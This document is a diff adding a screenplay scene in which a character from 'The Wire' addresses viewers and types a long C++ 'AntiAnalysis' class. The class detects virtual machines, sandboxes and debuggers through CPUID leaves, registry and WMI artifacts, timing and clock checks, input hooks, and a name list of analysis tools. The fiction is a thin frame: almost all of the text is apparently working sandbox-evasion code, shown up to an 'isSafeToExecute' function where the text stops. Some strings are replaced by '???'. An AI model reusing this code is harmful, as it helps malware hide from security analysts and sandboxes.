@@ -1,0 +1,852 @@
+FADE IN:
+
+INT. ABANDONDED WAREHOUSE - NIGHT
+
+A single bare bulb swings overhead. A table in the center holds a laptop, some papers, coffee cups. STRINGER BELL stands at the head, typing on the laptop. AVON BARKSDALE leans against a pillar, arms crossed. WEE-BEY BRICE sits at the table, cleaning his nails with a knife. POOT and BODIE lounge on crates. A YOUNG NEWCOMER stands silently in the shadows, observing.
+
+STRINGER
+(looking directly into the camera)
+You wanna run clean? You check your environment. And you do it *right*. And I'm talkin' to you at home too.
+
+He turns back to the laptop, starts typing rapidly. The screen is visible to the camera.
+
+STRINGER (CONT'D)
+First, the hardware. CPUID instruction. We check the hypervisor bit on leaf 1, ECX bit 31. Then we get the real vendor string from leaf 0 in EBX, EDX, ECX order. And if there's a hypervisor, we pull its vendor from leaf 0x40000000 and interface from 0x40000001. And we remember: hypervisor disclosure is optional and maskable. It don't mean sandbox by itself.
+
+The following complete code appears on the laptop screen as he types:
+
+```cpp
+#include <windows.h>
+#include <intrin.h>
+#include <vector>
+#include <string>
+#include <map>
+#include <cmath>
+#include <wbemidl.h>
+#include <comdef.h>
+#include <psapi.h>
+#include <tlhelp32.h>
+#include <mmsystem.h>
+#include <fstream>
+#include <sstream>
+#include <algorithm>
+#include <atomic>
+#pragma comment(lib, "wbemuuid.lib")
+#pragma comment(lib, "psapi.lib")
+#pragma comment(lib, "winmm.lib")
+
+class AntiAnalysis {
+private:
+    HHOOK hKeyboardHook = NULL;
+    HHOOK hMouseHook = NULL;
+    std::atomic<ULONG> injectedKeyboardCount = 0;
+    std::atomic<ULONG> physicalKeyboardCount = 0;
+    std::atomic<ULONG> injectedMouseCount = 0;
+    std::atomic<ULONG> physicalMouseCount = 0;
+    static AntiAnalysis* instance;
+
+    struct TimingCalibration {
+        double mean;
+        double stddev;
+        double zThreshold;
+        std::vector<double> baselineSamples;
+    };
+
+    struct CalibrationData {
+        double overallThreshold;
+        double interactionThreshold;
+        std::map<std::string, double> signalWeights;
+        TimingCalibration timingCalib;
+        std::vector<std::map<std::string, double>> labeledSamples;
+    } calibration;
+
+    struct SignalResult {
+        std::string name;
+        double value;
+        std::string evidence;
+    };
+    std::vector<SignalResult> signals;
+
+    static LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
+        if (instance) return instance->KeyboardProc(nCode, wParam, lParam);
+        return CallNextHookEx(NULL, nCode, wParam, lParam);
+    }
+
+    LRESULT KeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
+        if (nCode == HC_ACTION) {
+            PKBDLLHOOKSTRUCT pKey = (PKBDLLHOOKSTRUCT)lParam;
+            if (pKey->flags & LLKHF_INJECTED) injectedKeyboardCount++;
+            else physicalKeyboardCount++;
+        }
+        return CallNextHookEx(hKeyboardHook, nCode, wParam, lParam);
+    }
+
+    static LRESULT CALLBACK LowLevelMouseProc(int nCode, WPARAM wParam, LPARAM lParam) {
+        if (instance) return instance->MouseProc(nCode, wParam, lParam);
+        return CallNextHookEx(NULL, nCode, wParam, lParam);
+    }
+
+    LRESULT MouseProc(int nCode, WPARAM wParam, LPARAM lParam) {
+        if (nCode == HC_ACTION) {
+            PMSLLHOOKSTRUCT pMouse = (PMSLLHOOKSTRUCT)lParam;
+            if (pMouse->flags & LLMHF_INJECTED) injectedMouseCount++;
+            else physicalMouseCount++;
+        }
+        return CallNextHookEx(hMouseHook, nCode, wParam, lParam);
+    }
+
+    std::string getCpuVendor() {
+        int cpuInfo[4];
+        char vendor[13] = {0};
+        __cpuid(cpuInfo, 0);
+        memcpy(vendor, &cpuInfo[1], 4);
+        memcpy(vendor + 4, &cpuInfo[3], 4);
+        memcpy(vendor + 8, &cpuInfo[2], 4);
+        return std::string(vendor, 12);
+    }
+
+    bool checkHypervisorBit() {
+        int cpuInfo[4];
+        __cpuid(cpuInfo, 1);
+        return (cpuInfo[2] & (1 << 31)) != 0;
+    }
+
+    std::string getHypervisorVendor() {
+        int cpuInfo[4];
+        char vendor[13] = {0};
+        __cpuidex(cpuInfo, 0x40000000, 0);
+        if (cpuInfo[0] == 0) return "";
+        memcpy(vendor, &cpuInfo[1], 4);
+        memcpy(vendor + 4, &cpuInfo[2], 4);
+        memcpy(vendor + 8, &cpuInfo[3], 4);
+        return std::string(vendor, 12);
+    }
+
+    std::string getHypervisorInterface() {
+        int cpuInfo[4];
+        char interface[13] = {0};
+        __cpuidex(cpuInfo, 0x40000001, 0);
+        if (cpuInfo[0] == 0) return "";
+        memcpy(interface, &cpuInfo[1], 4);
+        memcpy(interface + 4, &cpuInfo[2], 4);
+        memcpy(interface + 8, &cpuInfo[3], 4);
+        return std::string(interface, 12);
+    }
+
+    bool checkRegistryVmArtifacts() {
+        const struct {
+            HKEY root;
+            const char* subkey;
+            const char* valueName;
+        } checks[] = {
+            {HKEY_LOCAL_MACHINE, "HARDWARE\\DESCRIPTION\\System\\BIOS", "SystemManufacturer"},
+            {HKEY_LOCAL_MACHINE, "HARDWARE\\DESCRIPTION\\System\\BIOS", "SystemProductName"},
+            {HKEY_LOCAL_MACHINE, "HARDWARE\\DESCRIPTION\\System\\BIOS", "BIOSVendor"},
+            {HKEY_LOCAL_MACHINE, "HARDWARE\\DESCRIPTION\\System\\BIOS", "BIOSVersion"},
+            {HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Control\\SystemInformation", "SystemManufacturer"},
+            {HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Control\\SystemInformation", "SystemProductName"},
+            {HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\Disk\\Enum", "0"},
+            {HKEY_LOCAL_MACHINE, "SOFTWARE\\VMware, Inc.\\VMware Tools", NULL},
+            {HKEY_LOCAL_MACHINE, "SOFTWARE\\Oracle\\VirtualBox Guest Additions", NULL},
+            {HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\VBoxGuest", NULL},
+            {HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\vmci", NULL}
+        };
+
+        bool found = false;
+        for (const auto& check : checks) {
+            HKEY hKey;
+            LONG result = RegOpenKeyExA(check.root, check.subkey, 0, KEY_READ, &hKey);
+            if (result != ERROR_SUCCESS) continue;
+
+            if (check.valueName == NULL) {
+                found = true;
+                RegCloseKey(hKey);
+                break;
+            }
+
+            char value[256] = {0};
+            DWORD size = sizeof(value);
+            DWORD type;
+            result = RegQueryValueExA(hKey, check.valueName, NULL, &type, (LPBYTE)value, &size);
+            RegCloseKey(hKey);
+
+            if (result == ERROR_SUCCESS && type == REG_SZ) {
+                std::string valStr(value, size);
+                const char* indicators[] = {"VMware", "VirtualBox", "QEMU", "Xen", "KVM", "??? Hv", "Virtual", "VBox"};
+                for (const char* ind : indicators) {
+                    if (valStr.find(ind) != std::string::npos) {
+                        found = true;
+                        break;
+                    }
+                }
+                if (found) break;
+            }
+        }
+        return found;
+    }
+
+    bool queryWmiHardware(std::map<std::string, std::string>& properties) {
+        HRESULT hres;
+        IWbemLocator* pLoc = NULL;
+        IWbemServices* pSvc = NULL;
+        bool success = false;
+
+        hres = CoInitializeEx(0, COINIT_MULTITHREADED);
+        if (FAILED(hres)) return false;
+
+        hres = CoInitializeSecurity(
+            NULL, -1, NULL, NULL,
+            RPC_C_AUTHN_LEVEL_DEFAULT, RPC_C_IMP_LEVEL_IMPERSONATE,
+            NULL, EOAC_NONE, NULL);
+        if (FAILED(hres)) { CoUninitialize(); return false; }
+
+        hres = CoCreateInstance(CLSID_WbemLocator, 0, CLSCTX_INPROC_SERVER, IID_IWbemLocator, (LPVOID*)&pLoc);
+        if (FAILED(hres)) { CoUninitialize(); return false; }
+
+        hres = pLoc->ConnectServer(_bstr_t(L"ROOT\\CIMV2"), NULL, NULL, 0, NULL, 0, 0, &pSvc);
+        if (FAILED(hres)) { pLoc->Release(); CoUninitialize(); return false; }
+
+        hres = CoSetProxyBlanket(
+            pSvc, RPC_C_AUTHN_WINNT, RPC_C_AUTHZ_NONE, NULL,
+            RPC_C_AUTHN_LEVEL_CALL, RPC_C_IMP_LEVEL_IMPERSONATE, NULL, EOAC_NONE);
+        if (FAILED(hres)) { pSvc->Release(); pLoc->Release(); CoUninitialize(); return false; }
+
+        const char* queries[] = {
+            "SELECT Manufacturer, Model FROM Win32_ComputerSystem",
+            "SELECT Manufacturer, SerialNumber, SMBIOSBIOSVersion FROM Win32_BIOS",
+            "SELECT Manufacturer, Product, SerialNumber FROM Win32_BaseBoard",
+            "SELECT Vendor, Name, IdentifyingNumber, UUID FROM Win32_ComputerSystemProduct"
+        };
+        const char* prefixes[] = {"ComputerSystem", "BIOS", "BaseBoard", "ComputerSystemProduct"};
+
+        for (int i = 0; i < 4; i++) {
+            IEnumWbemClassObject* pEnumerator = NULL;
+            hres = pSvc->ExecQuery(bstr_t("WQL"), bstr_t(queries[i]),
+                WBEM_FLAG_FORWARD_ONLY | WBEM_FLAG_RETURN_IMMEDIATELY, NULL, &pEnumerator);
+            if (FAILED(hres)) continue;
+
+            IWbemClassObject* pclsObj = NULL;
+            ULONG uReturn = 0;
+            hres = pEnumerator->Next(WBEM_INFINITE, 1, &pclsObj, &uReturn);
+            if (uReturn > 0) {
+                VARIANT vtProp;
+                VariantInit(&vtProp);
+
+                if (i == 0) {
+                    if (SUCCEEDED(pclsObj->Get(L"Manufacturer", 0, &vtProp, 0, 0)) && vtProp.vt == VT_BSTR)
+                        properties[std::string(prefixes[i]) + ".Manufacturer"] = _bstr_t(vtProp.bstrVal);
+                    VariantClear(&vtProp);
+                    if (SUCCEEDED(pclsObj->Get(L"Model", 0, &vtProp, 0, 0)) && vtProp.vt == VT_BSTR)
+                        properties[std::string(prefixes[i]) + ".Model"] = _bstr_t(vtProp.bstrVal);
+                    VariantClear(&vtProp);
+                } else if (i == 1) {
+                    if (SUCCEEDED(pclsObj->Get(L"Manufacturer", 0, &vtProp, 0, 0)) && vtProp.vt == VT_BSTR)
+                        properties[std::string(prefixes[i]) + ".Manufacturer"] = _bstr_t(vtProp.bstrVal);
+                    VariantClear(&vtProp);
+                    if (SUCCEEDED(pclsObj->Get(L"SerialNumber", 0, &vtProp, 0, 0)) && vtProp.vt == VT_BSTR)
+                        properties[std::string(prefixes[i]) + ".SerialNumber"] = _bstr_t(vtProp.bstrVal);
+                    VariantClear(&vtProp);
+                    if (SUCCEEDED(pclsObj->Get(L"SMBIOSBIOSVersion", 0, &vtProp, 0, 0)) && vtProp.vt == VT_BSTR)
+                        properties[std::string(prefixes[i]) + ".SMBIOSBIOSVersion"] = _bstr_t(vtProp.bstrVal);
+                    VariantClear(&vtProp);
+                } else if (i == 2) {
+                    if (SUCCEEDED(pclsObj->Get(L"Manufacturer", 0, &vtProp, 0, 0)) && vtProp.vt == VT_BSTR)
+                        properties[std::string(prefixes[i]) + ".Manufacturer"] = _bstr_t(vtProp.bstrVal);
+                    VariantClear(&vtProp);
+                    if (SUCCEEDED(pclsObj->Get(L"Product", 0, &vtProp, 0, 0)) && vtProp.vt == VT_BSTR)
+                        properties[std::string(prefixes[i]) + ".Product"] = _bstr_t(vtProp.bstrVal);
+                    VariantClear(&vtProp);
+                    if (SUCCEEDED(pclsObj->Get(L"SerialNumber", 0, &vtProp, 0, 0)) && vtProp.vt == VT_BSTR)
+                        properties[std::string(prefixes[i]) + ".SerialNumber"] = _bstr_t(vtProp.bstrVal);
+                    VariantClear(&vtProp);
+                } else if (i == 3) {
+                    if (SUCCEEDED(pclsObj->Get(L"Vendor", 0, &vtProp, 0, 0)) && vtProp.vt == VT_BSTR)
+                        properties[std::string(prefixes[i]) + ".Vendor"] = _bstr_t(vtProp.bstrVal);
+                    VariantClear(&vtProp);
+                    if (SUCCEEDED(pclsObj->Get(L"Name", 0, &vtProp, 0, 0)) && vtProp.vt == VT_BSTR)
+                        properties[std::string(prefixes[i]) + ".Name"] = _bstr_t(vtProp.bstrVal);
+                    VariantClear(&vtProp);
+                    if (SUCCEEDED(pclsObj->Get(L"IdentifyingNumber", 0, &vtProp, 0, 0)) && vtProp.vt == VT_BSTR)
+                        properties[std::string(prefixes[i]) + ".IdentifyingNumber"] = _bstr_t(vtProp.bstrVal);
+                    VariantClear(&vtProp);
+                    if (SUCCEEDED(pclsObj->Get(L"UUID", 0, &vtProp, 0, 0)) && vtProp.vt == VT_BSTR)
+                        properties[std::string(prefixes[i]) + ".UUID"] = _bstr_t(vtProp.bstrVal);
+                    VariantClear(&vtProp);
+                }
+                pclsObj->Release();
+            }
+            pEnumerator->Release();
+        }
+
+        pSvc->Release();
+        pLoc->Release();
+        CoUninitialize();
+        return !properties.empty();
+    }
+
+    double measureSerializedRdtsc() {
+        unsigned int dummy;
+        unsigned long long start, end;
+        __cpuid((int*)&dummy, 0);
+        start = __rdtsc();
+        __cpuid((int*)&dummy, 0);
+        end = __rdtsc();
+        return end - start;
+    }
+
+    double measureTimingAnomaly() {
+        const int numSamples = 100;
+        const int workIterations = 100000;
+        std::vector<double> samples;
+
+        double overhead = 0;
+        for (int i = 0; i < 10; i++) overhead += measureSerializedRdtsc();
+        overhead /= 10;
+
+        for (int i = 0; i < numSamples; i++) {
+            unsigned int dummy;
+            unsigned long long start, end;
+            __cpuid((int*)&dummy, 0);
+            start = __rdtsc();
+
+            volatile int x = 0;
+            for (int j = 0; j < workIterations; j++) x += j;
+
+            __cpuid((int*)&dummy, 0);
+            end = __rdtsc();
+            samples.push_back(end - start - overhead);
+        }
+
+        double sum = 0.0;
+        for (auto s : samples) sum += s;
+        double mean = sum / samples.size();
+
+        if (!calibration.timingCalib.baselineSamples.empty()) {
+            double baselineSum = 0.0;
+            for (auto s : calibration.timingCalib.baselineSamples) baselineSum += s;
+            double baselineMean = baselineSum / calibration.timingCalib.baselineSamples.size();
+
+            double baselineSqSum = 0.0;
+            for (auto s : calibration.timingCalib.baselineSamples) baselineSqSum += (s - baselineMean) * (s - baselineMean);
+            double baselineStddev = sqrt(baselineSqSum / calibration.timingCalib.baselineSamples.size());
+
+            if (baselineStddev > 0) {
+                double zScore = fabs(mean - baselineMean) / baselineStddev;
+                if (zScore > calibration.timingCalib.zThreshold) {
+                    signals.push_back({"timing_anomaly", zScore, "Timing anomaly (z-score: " + std::to_string(zScore) + " > threshold: " + std::to_string(calibration.timingCalib.zThreshold) + " from loaded baseline samples)"});
+                    return zScore;
+                }
+            }
+        } else if (calibration.timingCalib.stddev > 0) {
+            double zScore = fabs(mean - calibration.timingCalib.mean) / calibration.timingCalib.stddev;
+            if (zScore > calibration.timingCalib.zThreshold) {
+                signals.push_back({"timing_anomaly", zScore, "Timing anomaly (z-score: " + std::to_string(zScore) + " > threshold: " + std::to_string(calibration.timingCalib.zThreshold) + ")"});
+                return zScore;
+            }
+        }
+
+        signals.push_back({"timing_anomaly", 0.0, "Timing within range (z-score: " + std::to_string(fabs(mean - calibration.timingCalib.mean) / calibration.timingCalib.stddev) + ")"});
+        return 0.0;
+    }
+
+    bool checkHumanInteraction() {
+        LASTINPUTINFO lastInputInfo;
+        lastInputInfo.cbSize = sizeof(LASTINPUTINFO);
+        if (!GetLastInputInfo(&lastInputInfo)) return false;
+        DWORD idleTime = GetTickCount() - lastInputInfo.dwTime;
+
+        bool isRemote = GetSystemMetrics(SM_REMOTESESSION) != 0;
+
+        bool hasAccessibility = false;
+        HANDLE hProcessSnap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+        if (hProcessSnap != INVALID_HANDLE_VALUE) {
+            PROCESSENTRY32 pe32;
+            pe32.dwSize = sizeof(PROCESSENTRY32);
+            if (Process32First(hProcessSnap, &pe32)) {
+                do {
+                    std::string exeName = pe32.szExeFile;
+                    if (exeName == "osk.exe" || exeName == "Narrator.exe" || exeName == "Magnify.exe") {
+                        hasAccessibility = true;
+                        break;
+                    }
+                } while (Process32Next(hProcessSnap, &pe32));
+            }
+            CloseHandle(hProcessSnap);
+        }
+
+        bool isKiosk = false;
+        HKEY hKey;
+        if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, "SOFTWARE\\???\\Windows\\CurrentVersion\\AssignedAccess", 0, KEY_READ, &hKey) == ERROR_SUCCESS) {
+            isKiosk = true;
+            RegCloseKey(hKey);
+        }
+
+        ULONG totalInjected = injectedKeyboardCount + injectedMouseCount;
+        ULONG totalPhysical = physicalKeyboardCount + physicalMouseCount;
+        bool hasInjectedInput = (totalInjected > 0);
+
+        if (isRemote || hasAccessibility || isKiosk) {
+            signals.push_back({"human_interaction", 1.0, "Remote session, accessibility tools, or kiosk mode detected"});
+            return true;
+        }
+
+        if (hasInjectedInput) {
+            signals.push_back({"human_interaction", 0.5, "Injected input detected via low-level hooks (LLKHF_INJECTED/LLMHF_INJECTED). Note: SendInput also updates GetLastInputInfo, so idle time alone cannot distinguish injected input from real user."});
+            return true;
+        }
+
+        if (idleTime < calibration.interactionThreshold) {
+            signals.push_back({"human_interaction", 1.0, "Recent human interaction detected (idle time: " + std::to_string(idleTime) + "ms)"});
+            return true;
+        }
+
+        signals.push_back({"human_interaction", 0.0, "No recent human interaction (idle time: " + std::to_string(idleTime) + "ms) - weak evidence"});
+        return false;
+    }
+
+    bool checkSandboxProcesses() {
+        const char* sandboxProcesses[] = {
+            "vboxservice.exe", "vboxtray.exe", "vmtoolsd.exe", "vmsrvc.exe",
+            "qemu-ga.exe", "xenservice.exe", "debugger.exe", "ollydbg.exe",
+            "x64dbg.exe", "ida.exe", "procmon.exe", "sandboxie.exe",
+            "sbiectrl.exe", "sandboxiedcomlaunch.exe"
+        };
+
+        HANDLE hProcessSnap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+        if (hProcessSnap == INVALID_HANDLE_VALUE) return false;
+
+        PROCESSENTRY32 pe32;
+        pe32.dwSize = sizeof(PROCESSENTRY32);
+        if (!Process32First(hProcessSnap, &pe32)) {
+            CloseHandle(hProcessSnap);
+            return false;
+        }
+
+        bool found = false;
+        do {
+            if (pe32.th32ProcessID == 0 || pe32.th32ProcessID == 4) continue;
+
+            std::string exeName = pe32.szExeFile;
+            for (const char* proc : sandboxProcesses) {
+                if (_stricmp(exeName.c_str(), proc) == 0) {
+                    found = true;
+                    signals.push_back({"sandbox_process", 1.0, "Sandbox process detected: " + exeName});
+                    break;
+                }
+            }
+            if (found) break;
+
+            HANDLE hProcess = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE, pe32.th32ProcessID);
+            if (hProcess == NULL) {
+                hProcess = OpenProcess(PROCESS_QUERY_INFORMATION, FALSE, pe32.th32ProcessID);
+                if (hProcess == NULL) continue;
+            }
+
+            USHORT processMachine = 0, nativeMachine = 0;
+            if (IsWow64Process2(hProcess, &processMachine, &nativeMachine)) {
+                std::string machineType;
+                if (processMachine == IMAGE_FILE_MACHINE_I386) machineType = "x86";
+                else if (processMachine == IMAGE_FILE_MACHINE_AMD64) machineType = "x64";
+                else if (processMachine == IMAGE_FILE_MACHINE_ARM64) machineType = "ARM64";
+                else machineType = "Unknown";
+
+                std::string nativeType;
+                if (nativeMachine == IMAGE_FILE_MACHINE_I386) nativeType = "x86";
+                else if (nativeMachine == IMAGE_FILE_MACHINE_AMD64) nativeType = "x64";
+                else if (nativeMachine == IMAGE_FILE_MACHINE_ARM64) nativeType = "ARM64";
+                else nativeType = "Unknown";
+
+                signals.push_back({"process_bitness", 0.0, "Process " + exeName + " is " + machineType + " on " + nativeType + " system (IsWow64Process2)"});
+            }
+
+            HMODULE hMods[1024];
+            DWORD cbNeeded;
+            if (EnumProcessModulesEx(hProcess, hMods, sizeof(hMods), &cbNeeded, LIST_MODULES_ALL)) {
+                DWORD numMods = cbNeeded / sizeof(HMODULE);
+                for (DWORD i = 0; i < numMods; i++) {
+                    char szModName[MAX_PATH];
+                    if (GetModuleFileNameExA(hProcess, hMods[i], szModName, sizeof(szModName))) {
+                        std::string modName = szModName;
+                        std::transform(modName.begin(), modName.end(), modName.begin(), ::tolower);
+                        for (const char* proc : sandboxProcesses) {
+                            std::string procLower = proc;
+                            std::transform(procLower.begin(), procLower.end(), procLower.begin(), ::tolower);
+                            if (modName.find(procLower) != std::string::npos) {
+                                found = true;
+                                signals.push_back({"sandbox_module", 1.0, "Sandbox module detected: " + modName});
+                                break;
+                            }
+                        }
+                        if (found) break;
+                    }
+                }
+            }
+            CloseHandle(hProcess);
+            if (found) break;
+        } while (Process32Next(hProcessSnap, &pe32));
+
+        CloseHandle(hProcessSnap);
+        if (!found) {
+            signals.push_back({"sandbox_process", 0.0, "No sandbox processes/modules found (list may be incomplete)"});
+        }
+        return found;
+    }
+
+    bool checkTimeConsistency() {
+        LARGE_INTEGER freq, start, end;
+        QueryPerformanceFrequency(&freq);
+
+        QueryPerformanceCounter(&start);
+        Sleep(1000);
+        QueryPerformanceCounter(&end);
+        double elapsed = (double)(end.QuadPart - start.QuadPart) / freq.QuadPart * 1000;
+        if (elapsed < 900) {
+            signals.push_back({"time_consistency", 1.0, "Sleep duration too short - possible time acceleration (fixed sleep is NOT a guaranteed sandbox bypass)"});
+            return false;
+        }
+
+        QueryPerformanceCounter(&start);
+        for (int i = 0; i < 5; i++) Sleep(200);
+        QueryPerformanceCounter(&end);
+        elapsed = (double)(end.QuadPart - start.QuadPart) / freq.QuadPart * 1000;
+        if (elapsed < 800 || elapsed > 1200) {
+            signals.push_back({"time_consistency", 1.0, "Multiple sleep duration inconsistent"});
+            return false;
+        }
+
+        DWORD tickStart = GetTickCount64();
+        QueryPerformanceCounter(&start);
+        Sleep(500);
+        DWORD tickEnd = GetTickCount64();
+        QueryPerformanceCounter(&end);
+
+        double tickElapsed = tickEnd - tickStart;
+        double qpcElapsed = (double)(end.QuadPart - start.QuadPart) / freq.QuadPart * 1000;
+        if (fabs(tickElapsed - qpcElapsed) > 100) {
+            signals.push_back({"time_consistency", 1.0, "Cross-clock inconsistency detected"});
+            return false;
+        }
+
+        signals.push_back({"time_consistency", 0.0, "Time consistency checks passed"});
+        return true;
+    }
+
+    bool loadCalibration(const std::string& filename) {
+        std::ifstream file(filename);
+        if (!file.is_open()) return false;
+
+        std::string line;
+        while (std::getline(file, line)) {
+            if (line.empty() || line[0] == '#') continue;
+            size_t pos = line.find('=');
+            if (pos == std::string::npos) continue;
+
+            std::string key = line.substr(0, pos);
+            std::string value = line.substr(pos + 1);
+            key.erase(0, key.find_first_not_of(" \t"));
+            key.erase(key.find_last_not_of(" \t") + 1);
+            value.erase(0, value.find_first_not_of(" \t"));
+            value.erase(value.find_last_not_of(" \t") + 1);
+
+            if (key == "overall_threshold") calibration.overallThreshold = std::stod(value);
+            else if (key == "interaction_threshold") calibration.interactionThreshold = std::stod(value);
+            else if (key == "zThreshold") calibration.timingCalib.zThreshold = std::stod(value);
+            else if (key == "timing_mean") calibration.timingCalib.mean = std::stod(value);
+            else if (key == "timing_stddev") calibration.timingCalib.stddev = std::stod(value);
+            else if (key.find("weight_") == 0) {
+                std::string signal = key.substr(7);
+                calibration.signalWeights[signal] = std::stod(value);
+            } else if (key.find("timing_sample_") == 0) {
+                try {
+                    int index = std::stoi(key.substr(14));
+                    if (index >= (int)calibration.timingCalib.baselineSamples.size())
+                        calibration.timingCalib.baselineSamples.resize(index + 1);
+                    calibration.timingCalib.baselineSamples[index] = std::stod(value);
+                } catch (...) {}
+            } else if (key == "sample_count") {
+                int count = std::stoi(value);
+                calibration.labeledSamples.resize(count);
+            } else if (key.find("sample_") == 0) {
+                try {
+                    size_t firstUnderscore = key.find('_', 7);
+                    size_t secondUnderscore = key.find('_', firstUnderscore + 1);
+                    if (firstUnderscore != std::string::npos) {
+                        int index = std::stoi(key.substr(7, firstUnderscore - 7));
+                        if (index >= 0 && index < (int)calibration.labeledSamples.size()) {
+                            std::string field = key.substr(firstUnderscore + 1);
+                            calibration.labeledSamples[index][field] = std::stod(value);
+                        }
+                    }
+                } catch (...) {}
+            }
+        }
+
+        if (!calibration.timingCalib.baselineSamples.empty()) {
+            double sum = 0.0;
+            for (auto s : calibration.timingCalib.baselineSamples) sum += s;
+            calibration.timingCalib.mean = sum / calibration.timingCalib.baselineSamples.size();
+            double sq_sum = 0.0;
+            for (auto s : calibration.timingCalib.baselineSamples) sq_sum += (s - calibration.timingCalib.mean) * (s - calibration.timingCalib.mean);
+            calibration.timingCalib.stddev = sqrt(sq_sum / calibration.timingCalib.baselineSamples.size());
+        }
+
+        return true;
+    }
+
+    void evaluateCalibration() {
+        int truePositives = 0, trueNegatives = 0, falsePositives = 0, falseNegatives = 0;
+
+        for (const auto& sample : calibration.labeledSamples) {
+            auto it = sample.find("label");
+            if (it == sample.end()) continue;
+            bool isSandbox = it->second > 0.5;
+
+            double score = 0.0;
+            for (const auto& signal : sample) {
+                if (signal.first == "label") continue;
+                auto weightIt = calibration.signalWeights.find(signal.first);
+                if (weightIt != calibration.signalWeights.end()) {
+                    score += signal.second * weightIt->second;
+                }
+            }
+
+            bool predicted = score > calibration.overallThreshold;
+            if (isSandbox && predicted) truePositives++;
+            else if (!isSandbox && !predicted) trueNegatives++;
+            else if (!isSandbox && predicted) falsePositives++;
+            else if (isSandbox && !predicted) falseNegatives++;
+        }
+
+        int totalNegatives = trueNegatives + falsePositives;
+        int totalPositives = truePositives + falseNegatives;
+        double falsePositiveRate = totalNegatives > 0 ? (double)falsePositives / totalNegatives : 0.0;
+        double falseNegativeRate = totalPositives > 0 ? (double)falseNegatives / totalPositives : 0.0;
+
+        printf("Calibration Results (from loaded samples):\n");
+        printf("  True Positives: %d, True Negatives: %d\n", truePositives, trueNegatives);
+        printf("  False Positives: %d, False Negatives: %d\n", falsePositives, falseNegatives);
+        printf("  False Positive Rate: %.4f, False Negative Rate: %.4f\n", falsePositiveRate, falseNegativeRate);
+    }
+
+public:
+    AntiAnalysis(const std::string& calibFile = "") {
+        instance = this;
+        calibration.overallThreshold = 1.5;
+        calibration.interactionThreshold = 300000;
+        calibration.signalWeights["hypervisor_bit"] = 0.3;
+        calibration.signalWeights["hypervisor_vendor"] = 0.4;
+        calibration.signalWeights["registry_vm"] = 0.2;
+        calibration.signalWeights["wmi_vm"] = 0.3;
+        calibration.signalWeights["timing_anomaly"] = 0.5;
+        calibration.signalWeights["no_interaction"] = 0.2;
+        calibration.signalWeights["sandbox_process"] = 0.4;
+        calibration.signalWeights["time_inconsistency"] = 0.3;
+        calibration.timingCalib.mean = 1000000.0;
+        calibration.timingCalib.stddev = 10000.0;
+        calibration.timingCalib.zThreshold = 3.0;
+
+        hKeyboardHook = SetWindowsHookExW(WH_KEYBOARD_LL, LowLevelKeyboardProc, NULL, 0);
+        hMouseHook = SetWindowsHookExW(WH_MOUSE_LL, LowLevelMouseProc, NULL, 0);
+
+        if (!calibFile.empty()) loadCalibration(calibFile);
+    }
+
+    ~AntiAnalysis() {
+        if (hKeyboardHook) UnhookWindowsHookEx(hKeyboardHook);
+        if (hMouseHook) UnhookWindowsHookEx(hMouseHook);
+        instance = NULL;
+    }
+
+    double calculateScore() {
+        signals.clear();
+        double score = 0.0;
+
+        bool hypervisorBit = checkHypervisorBit();
+        std::string hypervisorVendor = getHypervisorVendor();
+        std::string cpuVendor = getCpuVendor();
+
+        if (hypervisorBit) {
+            signals.push_back({"hypervisor_bit", 1.0, "Hypervisor bit set (ECX bit 31 of CPUID leaf 1) - optional and maskable"});
+            score += calibration.signalWeights["hypervisor_bit"];
+        } else {
+            signals.push_back({"hypervisor_bit", 0.0, "Hypervisor bit not set (may be masked by hypervisor)"});
+        }
+
+        if (!hypervisorVendor.empty()) {
+            signals.push_back({"hypervisor_vendor", 1.0, "Hypervisor vendor: " + hypervisorVendor + " (from leaf 0x40000000)"});
+            score += calibration.signalWeights["hypervisor_vendor"];
+        } else {
+            signals.push_back({"hypervisor_vendor", 0.0, "No hypervisor vendor string"});
+        }
+
+        bool registryVm = checkRegistryVmArtifacts();
+        if (registryVm) {
+            signals.push_back({"registry_vm", 1.0, "VM artifacts found in registry (non-conclusive, legitimate-VM false positives possible)"});
+            score += calibration.signalWeights["registry_vm"];
+        } else {
+            signals.push_back({"registry_vm", 0.0, "No VM artifacts in registry (non-conclusive)"});
+        }
+
+        std::map<std::string, std::string> wmiProps;
+        if (queryWmiHardware(wmiProps)) {
+            bool wmiVm = false;
+            for (const auto& prop : wmiProps) {
+                std::string val = prop.second;
+                std::transform(val.begin(), val.end(), val.begin(), ::tolower);
+                if (val.find("vmware") != std::string::npos || val.find("virtualbox") != std::string::npos ||
+                    val.find("qemu") != std::string::npos || val.find("xen") != std::string::npos ||
+                    val.find("kvm") != std::string::npos) {
+                    wmiVm = true;
+                    break;
+                }
+            }
+            if (wmiVm) {
+                signals.push_back({"wmi_vm", 1.0, "VM indicators in WMI (deployment-specific heuristics)"});
+                score += calibration.signalWeights["wmi_vm"];
+            } else {
+                signals.push_back({"wmi_vm", 0.0, "No VM indicators in WMI (deployment-specific heuristics)"});
+            }
+        }
+
+        double timingScore = measureTimingAnomaly();
+        if (timingScore > calibration.timingCalib.zThreshold) {
+            score += calibration.signalWeights["timing_anomaly"];
+        }
+
+        bool hasInteraction = checkHumanInteraction();
+        if (!hasInteraction) {
+            score += calibration.signalWeights["no_interaction"];
+        }
+
+        bool sandboxProcess = checkSandboxProcesses();
+        if (sandboxProcess) {
+            score += calibration.signalWeights["sandbox_process"];
+        }
+
+        bool timeConsistent = checkTimeConsistency();
+        if (!timeConsistent) score += calibration.signalWeights["time_inconsistency"];
+
+        if (hypervisorBit && !registryVm && !sandboxProcess && timingScore < calibration.timingCalib.zThreshold) {
+            signals.push_back({"contradiction", 0.0, "Contradictory evidence: Hypervisor bit set but no supporting VM indicators"});
+        }
+
+        return score;
+    }
+
+    bool isSafeToExecute() {
